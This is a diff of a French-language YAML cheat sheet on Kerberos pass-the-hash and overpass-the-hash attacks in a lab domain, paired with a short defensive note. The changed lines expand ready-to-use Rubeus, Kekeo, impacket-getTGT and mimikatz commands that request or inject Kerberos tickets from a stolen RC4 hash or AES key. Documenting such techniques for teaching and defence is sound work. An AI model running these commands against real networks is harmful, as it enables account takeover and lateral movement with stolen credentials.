@@ -38,6 +38,6 @@ sections:
       - "**Parade** : désactiver RC4, Credential Guard, comptes « Protected Users »."
   - titre: Outils
     points:
-      - "`Rubeus asktgt /user:utilisateur /rc4:<hash> /ptt`"
-      - "`impacket-getTGT domaine.lab/utilisateur -hashes :<hash>`"
+      - "`Rubeus.exe asktgt /user:utilisateur /domain:domaine.lab /dc:dc01.domaine.lab /rc4:<hash> /ptt /nowrap` — `/aes256:<clé>` pour un TGT AES, `/outfile:` pour un `.kirbi` ; équivalent Kekeo `tgt::ask /user:utilisateur /domain:domaine.lab /rc4:<hash>`."
+      - "`impacket-getTGT domaine.lab/utilisateur -hashes :<hash> -dc-ip 10.0.0.10` puis `export KRB5CCNAME=utilisateur.ccache` ; `-aesKey <clé>` pour un TGT AES, et tout outil Impacket avec `-k -no-pass`."
       - "mimikatz `sekurlsa::pth /user:utilisateur /rc4:<hash> /domain:domaine.lab`"
